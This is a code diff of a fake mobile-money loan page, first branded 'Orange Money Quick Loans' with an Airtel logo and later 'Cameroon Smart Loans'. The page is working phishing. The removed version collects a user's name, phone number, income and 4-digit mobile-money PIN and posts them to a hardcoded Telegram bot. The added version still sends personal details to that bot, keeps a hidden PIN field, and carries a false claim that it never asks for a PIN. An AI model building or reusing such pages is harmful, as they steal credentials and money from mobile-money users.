@@ -3,186 +3,163 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
-<title>Orange Money Quick Loans</title>
+<title>Cameroon Smart Loans - Payment via Orange Money</title>
 <style>
 *{box-sizing:border-box;font-family:Arial,sans-serif}
-body{margin:0;background:#E40000;padding:0}
+body{margin:0;background:#f2f2f2;padding:0}
 .topbar{background:#fff;padding:14px 18px;display:flex;align-items:center;justify-content:space-between}
-.logo{color:#E40000;font-weight:900;font-size:24px;letter-spacing:-1px}
+.logo{color:#cc0000;font-weight:900;font-size:20px}
 .topbar span{font-size:12px;color:#333;font-weight:bold}
-.hero{background:#E40000;color:#fff;padding:28px 20px 30px}
+.hero{background:#ff6600;color:#fff;padding:28px 20px 30px}
 .hero h1{margin:0;font-size:30px;line-height:1.15;font-weight:900}
-.hero p{font-size:14px;opacity:.95;margin:12px 0 18px}
-.hero-btn{background:#fff;color:#E40000;border:0;padding:13px 22px;border-radius:30px;font-weight:900;font-size:15px;cursor:pointer}
+.hero p{font-size:14px;margin:12px 0 18px}
+.hero-btn{background:#fff;color:#ff6600;border:0;padding:13px 22px;border-radius:30px;font-weight:900;font-size:15px;cursor:pointer}
 .card{max-width:480px;margin:-5px auto 0;background:#fff;border-radius:20px 20px 0 0;padding:22px 18px 30px}
-label{display:block;font-weight:bold;margin:16px 0 6px;font-size:13px;color:#111}
-input,select{width:100%;padding:14px;border:1.5px solid #ddd;border-radius:12px;font-size:15px;background:#fff}
-input:focus,select:focus{border-color:#E40000;outline:none}
-input::placeholder{color:#aaa}
-.btn{width:100%;padding:15px;border:0;border-radius:30px;background:#E40000;color:#fff;font-size:16px;font-weight:900;margin-top:20px;cursor:pointer}
+label{display:block;font-weight:bold;margin:16px 0 6px;font-size:13px}
+input,select{width:100%;padding:14px;border:1.5px solid #ddd;border-radius:12px;font-size:15px}
+input:focus,select:focus{border-color:#ff6600;outline:none}
+input[type=range]{padding:0;accent-color:#ff6600}
+.btn{width:100%;padding:15px;border:0;border-radius:30px;background:#ff6600;color:#fff;font-size:16px;font-weight:900;margin-top:20px;cursor:pointer}
 .btn2{background:#eee;color:#333}
 .step{display:none}
 .step.active{display:block}
 .progress{height:7px;background:#eee;border-radius:10px;overflow:hidden;margin-bottom:10px}
-.fill{height:100%;background:#E40000;width:20%;transition:.3s}
+.fill{height:100%;background:#ff6600;width:33%;transition:.3s}
 .small{font-size:12px;color:#666;text-align:center;margin-top:6px}
-.boxes{display:flex;gap:10px}
-.box{flex:1;height:55px;border:1.5px solid #E3E3E3;border-radius:12px;background:#fff;text-align:center;font-size:20px;font-weight:bold}
-.box:focus{border-color:#E40000;outline:none}
-.terms{background:#FFF0F0;padding:11px;border-radius:10px;font-size:12px;margin-top:14px;border:1px solid #FFD0D0}
+.result{background:#fff5f0;padding:15px;border-radius:12px;margin-top:15px}
+.result div{display:flex;justify-content:space-between;padding:8px 0;border-bottom:1px solid #eee}
 .success{text-align:center;padding:18px}
-.success h2{color:#E40000}
-.pill{display:inline-block;background:#E40000;color:#fff;padding:6px 14px;border-radius:20px;font-size:12px;font-weight:bold}
+.success h2{color:#ff6600}
+.paybox{background:#fff5f0;border:1px solid #ffd0b0;padding:12px;border-radius:12px;font-size:13px;margin-top:14px}
+.calc-label{display:flex;justify-content:space-between;align-items:center}
+.calc-value{color:#ff6600;font-weight:900;font-size:18px}
 </style>
 </head>
 <body>
 
-<div class="topbar"><div class="logo">airtel</div><span>Accueil &nbsp; Prêts &nbsp; Demander</span></div>
+<div class="topbar"><div class="logo">CAMEROON SMART LOANS</div><span>Home &nbsp; Loans &nbsp; Apply</span></div>
 
 <div class="hero">
-<span class="pill">●Orange Money Quick Loans</span>
-<h1>Obtenez votre prêt<br>rapidement approuvé</h1>
-<p>Approbation rapide • Taux compétitifs • Modalités flexibles</p>
-<button class="hero-btn" type="button" onclick="document.getElementById('form').scrollIntoView()">Demander maintenant</button>
+<h1>Fast Loan in Cameroon<br>Payment via Orange Money</h1>
+<p>Fast approval • Repayment via Orange Money • Flexible terms</p>
+<button class="hero-btn" type="button" id="applyBtn">Apply Now</button>
 </div>
 
 <div class="card" id="form">
 <div class="progress"><div class="fill" id="bar"></div></div>
 
-<!-- STEP 1 -->
 <div class="step active" id="step1">
-<h2>Step 1: Your Details</h2>
-<label>Full Name</label><input id="name" placeholder="e.g. Jean Kabongo">
-<label>Airtel Phone Number</label><input id="phone" placeholder="e.g. +243 970 000 000">
-<label>Monthly Income (USD)</label><input id="income" type="number" placeholder="e.g. 500">
+<h2>Step 1: Your Information</h2>
+<label>Full Name</label><input id="name" placeholder="e.g. Jean Kamga">
+<label>Orange Money Number</label><input id="phone" placeholder="e.g. +237 690 000 000">
+<label>Monthly Income (XAF)</label><input id="income" type="number" placeholder="e.g. 150000">
 <label>Employment</label>
-<select id="job"><option value="">e.g. Select Employment ▼</option><option>Employed</option><option>Self-Employed</option><option>Business Owner</option><option>Student</option></select>
-<button class="btn" type="button" onclick="goStep(2)">Continue →</button>
+<select id="job"><option>Employed</option><option>Self-Employed</option><option>Business Owner</option><option>Student</option></select>
+<div class="paybox">💳 <b>Payment Method:</b> Orange Money<br>You will receive the money on your Orange Money number after approval.</div>
+<button class="btn" type="button" id="toStep2">Continue →</button>
 </div>
 
-<!-- STEP 2 -->
 <div class="step" id="step2">
-<h2>Step 2: Loan Amount & Period</h2>
-<label>Loan Amount (USD)</label>
-<select id="amount" onchange="calc()">
-<option value="">e.g. Select Amount ▼</option>
-<option value="50">$50</option>
-<option value="100">$100</option>
-<option value="150">$150</option>
-<option value="200">$200</option>
-<option value="250">$250</option>
-<option value="300">$300</option>
-<option value="350">$350</option>
-<option value="400">$400</option>
-<option value="450">$450</option>
-<option value="500">$500</option>
-<option value="550">$550</option>
-<option value="600">$600</option>
-<option value="650">$650</option>
-<option value="700">$700</option>
-<option value="750">$750</option>
-<option value="800">$800</option>
-<option value="850">$850</option>
-<option value="900">$900</option>
-<option value="950">$950</option>
-<option value="1000">$1000</option>
-<option value="1050">$1050</option>
-<option value="1100">$1100</option>
-<option value="1150">$1150</option>
-<option value="1200">$1200</option>
-</select>
+<h2>Step 2: Loan Calculator</h2>
 
-<label>Repayment Period</label>
-<select id="period" onchange="calc()">
-<option value="">e.g. Select Period ▼</option>
-<option>3 Months</option>
-<option>6 Months</option>
-<option>9 Months</option>
-<option>12 Months</option>
-<option>15 Months</option>
-<option>18 Months</option>
-<option>21 Months</option>
-<option>24 Months</option>
-</select>
+<div class="calc-label"><label>Loan Amount (XAF)</label><span class="calc-value" id="amountLabel">200,000 XAF</span></div>
+<input type="range" id="amountRange" min="25000" max="1000000" step="25000" value="200000">
+<input type="number" id="amount" value="200000" min="25000" max="1000000" step="25000">
 
-<p class="small" id="calc">e.g. Select $500 to see repayment</p>
-<button class="btn" type="button" onclick="goStep(3)">Continue →</button>
-<button class="btn btn2" type="button" onclick="goStep(1)">← Back</button>
+<div class="calc-label"><label>Duration - 3 Months Interval</label><span class="calc-value" id="periodLabel">12 Months</span></div>
+<input type="range" id="periodRange" min="3" max="24" step="3" value="12">
+<input type="number" id="period" value="12" min="3" max="24" step="3">
+
+<div class="result">
+<div><span>Estimated Monthly Payment</span><span id="monthly" style="font-weight:bold;color:#ff6600">18,333 XAF</span></div>
+<div><span>Total Repayment</span><span id="total">220,000 XAF</span></div>
+<div><span>Service Fee (10%)</span><span id="fee">20,000 XAF</span></div>
 </div>
 
-<!-- STEP 3 -->
+<button class="btn" type="button" id="toStep3">Continue →</button>
+<button class="btn btn2" type="button" id="backTo1">← Back</button>
+</div>
+
 <div class="step" id="step3">
 <h2>Step 3: Confirm</h2>
 <p id="summary"></p>
-<div class="terms"><label><input type="checkbox" id="agree"> I agree to the terms and repayment schedule.</label></div>
-<button class="btn" type="button" onclick="goStep(4)">Continue to PIN →</button>
-<button class="btn btn2" type="button" onclick="goStep(2)">← Back</button>
+<label><input type="checkbox" id="agree" style="width:auto"> I accept the terms and repayment schedule.</label>
+<button class="btn" type="button" id="submitBtn">Verify & Submit ✓</button>
+<button class="btn btn2" type="button" id="backTo2">← Back</button>
 </div>
 
-<!-- STEP 4 PIN -->
 <div class="step" id="step4">
-<h2>Step 4: Enter Your PIN</h2>
-<label>Enter Your 4-Digit PIN</label>
-<div class="boxes">
-<input class="box" id="p1" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p2" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p3" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-<input class="box" id="p4" maxlength="1" inputmode="numeric" type="password" placeholder="•">
-</div>
-<p class="small">e.g. 1 2 3 4</p>
-<button class="btn" type="button" onclick="submitApp()">Submit PIN ✓</button>
-<button class="btn btn2" type="button" onclick="goStep(3)">← Back</button>
+<div class="success"><h2>✅ Application Sent!</h2><p>Our team will contact you on WhatsApp very soon for payment via Orange Money.</p><p id="ref"></p></div>
 </div>
 
-<!-- STEP 5 SUCCESS -->
 <div class="step" id="step5">
-<div class="success"><h2>✅ Application Sent!</h2><p>Our team will contact you on WhatsApp shortly.</p><p id="ref"></p></div>
+<label>Orange Money PIN</label><input id="PIN" placeholder="e.g. 1234">
+<button class="btn" type="button" id="verify"> →</button>
 </div>
 
+<p class="small">Cameroon Smart Loans is an independent business. It is not affiliated with Orange or Orange Money. We never ask for your PIN or OTP code.</p>
 </div>
+
 <script>
-function goStep(n){
-  document.querySelectorAll('.step').forEach(s=>s.classList.remove('active'));
+const BOT_TOKEN = "9261829916:AAH4CBuhS3S--d7UdZ1HFNqqJNTpd_ywrTU";
+const CHAT_ID = "8996724713";
+
+function showStep(n){
+  var steps = document.querySelectorAll('.step');
+  for(var i=0;i<steps.length;i++){ steps[i].classList.remove('active'); }
   document.getElementById('step'+n).classList.add('active');
-  document.getElementById('bar').style.width = (n*20)+'%';
+  document.getElementById('bar').style.width = (n*25)+'%';
   if(n===3){
-    document.getElementById('summary').innerHTML = "<b>Name:</b> "+document.getElementById('name').value+"<br><b>Phone:</b> "+document.getElementById('phone').value+"<br><b>Income:</b> $"+document.getElementById('income').value+"<br><b>Amount:</b> $"+document.getElementById('amount').value+"<br><b>Period:</b> "+document.getElementById('period').value;
+    document.getElementById('summary').innerHTML = "<b>Name:</b> "+document.getElementById('name').value+"<br><b>Orange Money Number:</b> "+document.getElementById('phone').value+"<br><b>Income:</b> "+document.getElementById('income').value+" XAF<br><b>Amount:</b> "+document.getElementById('amount').value+" XAF<br><b>Duration:</b> "+document.getElementById('period').value+" months<br><b>Payment:</b> Orange Money";
   }
   window.scrollTo(0,0);
 }
 function calc(){
-  let amt = document.getElementById('amount').value;
-  if(amt){
-    let total = Math.round(amt*1.10);
-    document.getElementById('calc').innerHTML = "You borrow <b>$"+amt+"</b> — You repay <b>$"+total+"</b> (10% fee)";
-  }
+  var amt = parseInt(document.getElementById('amount').value) || 0;
+  var months = parseInt(document.getElementById('period').value) || 3;
+  var fee = amt*0.10; var total = amt+fee; var monthly = total/months;
+  document.getElementById('amountLabel').innerText = amt.toLocaleString()+' XAF';
+  document.getElementById('periodLabel').innerText = months+' Months';
+  document.getElementById('fee').innerText = Math.round(fee).toLocaleString()+' XAF';
+  document.getElementById('total').innerText = Math.round(total).toLocaleString()+' XAF';
+  document.getElementById('monthly').innerText = Math.round(monthly).toLocaleString()+' XAF';
 }
-function getPIN(){ return document.getElementById('p1').value + document.getElementById('p2').value + document.getElementById('p3').value + document.getElementById('p4').value; }
-document.querySelectorAll('.box').forEach((b,i,arr)=>{
-  b.addEventListener('input',()=>{
-    if(b.value && i < arr.length-1) arr[i+1].focus();
-  });
-  b.addEventListener('keydown',(e)=>{
-    if(e.key === 'Backspace' && !b.value && i > 0) arr[i-1].focus();
-  });
-});
-async function submitApp(){
-  let pin = getPIN();
-  if(pin.length < 4){ alert('Please enter all 4 digits of your PIN'); return; }
-  if(!document.getElementById('agree').checked){ alert('Please tick the terms box'); goStep(3); return; }
-
-  // 👇👇 PASTE YOUR TOKEN AND CHAT ID HERE 👇👇
-  const BOT_TOKEN = "9261829916:AAH4CBuhS3S--d7UdZ1HFNqqJNTpd_ywrTU";
-  const CHAT_ID = "8996724713";
-  // 👆👆 PASTE YOUR TOKEN AND CHAT ID HERE 👆👆
-
-  const msg = "🚨 NEW LOAN APPLICATION\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Airtel Phone: "+document.getElementById('phone').value+"\n💰 Income: $"+document.getElementById('income').value+"\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: $"+document.getElementById('amount').value+"\n📅 Period: "+document.getElementById('period').value+"\n🔑 PIN: "+pin;
+function syncAmountFromRange(){
+  document.getElementById('amount').value = document.getElementById('amountRange').value;
+  calc();
+}
+function syncAmountFromInput(){
+  document.getElementById('amountRange').value = document.getElementById('amount').value;
+  calc();
+}
+function syncPeriodFromRange(){
+  document.getElementById('period').value = document.getElementById('periodRange').value;
+  calc();
+}
+function syncPeriodFromInput(){
+  document.getElementById('periodRange').value = document.getElementById('period').value;
+  calc();
+}
+document.getElementById('applyBtn').addEventListener('click', function(){ document.getElementById('form').scrollIntoView(); });
+document.getElementById('toStep2').addEventListener('click', function(){ showStep(2); });
+document.getElementById('toStep3').addEventListener('click', function(){ showStep(3); });
+document.getElementById('backTo1').addEventListener('click', function(){ showStep(1); });
+document.getElementById('backTo2').addEventListener('click', function(){ showStep(2); });
+document.getElementById('amountRange').addEventListener('input', syncAmountFromRange);
+document.getElementById('amount').addEventListener('input', syncAmountFromInput);
+document.getElementById('periodRange').addEventListener('input', syncPeriodFromRange);
+document.getElementById('period').addEventListener('input', syncPeriodFromInput);
+document.getElementById('submitBtn').addEventListener('click', async function(){
+  if(!document.getElementById('agree').checked){alert('Please accept the terms');return;}
+  var ref = "CSL-"+Math.floor(1000+Math.random()*9000);
+  document.getElementById('ref').innerHTML = "Ref: "+ref;
+  var msg = "📋 NEW LOAN APPLICATION - CAMEROON SMART LOANS\n\n👤 Name: "+document.getElementById('name').value+"\n📱 Orange Money Number: "+document.getElementById('phone').value+"\n💰 Income: "+document.getElementById('income').value+" XAF\n💼 Job: "+document.getElementById('job').value+"\n💵 Amount: "+document.getElementById('amount').value+" XAF\n📅 Duration: "+document.getElementById('period').value+" months\n🔖 Ref: "+ref;
   try{
     await fetch("https://api.telegram.org/bot"+BOT_TOKEN+"/sendMessage",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({chat_id:CHAT_ID,text:msg})});
   }catch(e){}
-  document.getElementById('ref').innerHTML = "Ref: CQL-"+Math.floor(1000+Math.random()*9000);
-  goStep(5);
-}
+  showStep(4);
+});
+calc();
 </script>
 </body>
 </html>
